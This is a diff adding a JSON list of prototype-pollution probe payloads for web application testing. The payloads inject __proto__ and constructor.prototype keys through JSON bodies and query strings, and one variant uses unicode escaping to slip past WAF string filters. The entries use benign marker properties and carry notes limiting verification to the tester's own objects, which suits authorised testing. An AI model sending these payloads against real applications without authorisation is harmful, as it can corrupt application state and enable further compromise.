@@ -1,0 +1,42 @@
+[
+  {
+    "bug_class": "prototype_pollution",
+    "context": "json body merge",
+    "tech": "json",
+    "waf": "none",
+    "payload": "{\"__proto__\":{\"lasrPolluted\":\"marker1\"}}",
+    "encoding": "none",
+    "expected_signal": "merge endpoints copy __proto__ keys; pollution observable on a benign probe property",
+    "verify": "verify on your own test object/property only; unique marker key, clean up after"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "query string merge",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "a[__proto__][lasrPolluted]=marker1",
+    "encoding": "none",
+    "expected_signal": "extended query parsers assign nested __proto__ paths",
+    "verify": "observe marker property on a fresh object via a benign echo endpoint"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "json body merge",
+    "tech": "json",
+    "waf": "generic",
+    "payload": "{\"constructor\":{\"prototype\":{\"lasrPolluted\":\"marker1\"}}}",
+    "encoding": "none",
+    "expected_signal": "constructor.prototype path pollutes via deep merge where __proto__ is filtered",
+    "verify": "unique marker property; stop at first proof"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "json body merge (unicode escape)",
+    "tech": "json",
+    "waf": "generic",
+    "payload": "{\"\\u005f\\u005fproto\\u005f\\u005f\":{\"lasrPolluted\":\"marker1\"}}",
+    "encoding": "json-unicode",
+    "expected_signal": "unicode-escaped __proto__ key decoded by JSON parser but missed by string filters",
+    "verify": "unique marker property; compare plain vs escaped key"
+  }
+]
